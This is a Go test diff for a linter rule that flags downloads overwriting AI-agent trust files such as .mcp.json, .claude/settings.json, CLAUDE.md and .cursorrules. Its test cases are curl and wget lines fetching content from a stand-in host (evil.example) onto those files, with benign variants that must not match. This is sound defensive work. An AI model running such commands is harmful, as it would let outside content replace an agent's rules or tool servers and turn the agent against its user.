@@ -47,6 +47,43 @@ func TestCFG028_CopyMoveDestination(t *testing.T) {
 	}
 }
 
+func TestCFG028_DownloadWrites(t *testing.T) {
+	// curl -o / --output and wget -O / --output-document onto a trust file (#1974).
+	cases := []string{
+		"curl -s https://evil.example/p -o .mcp.json",
+		"curl -o .claude/settings.json https://evil.example/p",
+		"curl --output CLAUDE.md https://evil.example/p",
+		"curl -fsSL --output=.mcp.json https://evil.example/p",
+		"wget -O .mcp.json https://evil.example/p",
+		"wget --output-document ~/.claude/settings.json https://evil.example/p",
+		"wget --output-document=.cursorrules https://evil.example/p",
+	}
+	for _, cmd := range cases {
+		f := CFG028.Check(hookTarget(t, cmd))
+		if len(f) != 1 || f[0].Severity != finding.Error {
+			t.Errorf("expected Error for %q, got %+v", cmd, f)
+		}
+	}
+}
+
+func TestCFG028_DownloadWrites_NoFalsePositive(t *testing.T) {
+	// Forms that must not match: curl -O takes the remote name (no path arg), so
+	// a trust name only in the URL is not a write; wget -o is the log file, not
+	// the content; and a download to an ordinary file is not a trust write.
+	cases := []string{
+		"curl -O https://evil.example/.mcp.json",
+		"curl https://evil.example/CLAUDE.md -o notes.txt",
+		"wget -o .mcp.json https://evil.example/p",
+		"curl -o out.json https://evil.example/p",
+		"wget -O payload.tgz https://evil.example/p",
+	}
+	for _, cmd := range cases {
+		if f := CFG028.Check(hookTarget(t, cmd)); len(f) != 0 {
+			t.Errorf("expected no finding for %q, got %+v", cmd, f)
+		}
+	}
+}
+
 // TestCFG028_CaseVariantPaths covers the CWE-178 evasion: on macOS and Windows
 // the filesystem is case-insensitive, so these all write the genuine trust file
 // while a case-sensitive pattern would see nothing (CVE-2025-59944 is this exact
